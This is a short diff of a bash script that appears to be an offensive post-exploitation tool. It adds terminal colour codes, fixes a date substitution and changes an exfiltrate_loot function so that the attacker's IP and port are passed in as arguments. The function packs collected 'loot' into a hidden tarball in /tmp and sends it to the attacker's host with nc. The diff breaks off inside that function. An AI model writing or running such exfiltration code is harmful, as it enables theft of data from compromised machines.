@@ -1,20 +1,27 @@
 #! /bin/bash
 
+# Color codes for UI
+RED='\e[31m'
+GREEN='\e[32m'
+BLUE='\e[34m'
+YELLOW='\e[33m'
+RESET='\e[0m'
+
 write_log(){
 	local file=$1
 	local msg=$2
-	echo -e "[$ (date '+%H:%M:%S')] $msg" >>"$LOG_DIR/$file"
+	echo -e "[$(date '+%H:%M:%S')] $msg" >>"$LOG_DIR/$file"
 }
 
 exfiltrate_loot(){
-	local attacker_ip="10.10.10.10" #Your IP Address"
-	local attacker_port="8080"
+	local attacker_ip=$1
+	local attacker_port=$2
 	local loot_file="/tmp/.leap_final.tar.gz"
 
-	echo -e "\n[*] Packaging loot for exfil"
+	echo -e "\n${BLUE}[*] Packaging loot for exfil${RESET}"
 	tar -czf "$loot_file" -C "$LOG_DIR" . 2>/dev/null
 
-	echo "[*] Attempting exfil to $attacker_ip:@attacker_port"
+	echo -e "${BLUE}[*] Attempting exfil to $attacker_ip:$attacker_port${RESET}"
 
 	if command -v nc >/dev/null; then
 		nc -w 3 "$attacker_ip" "$attacker_port" < "$loot_file" >/dev/null 2>&1
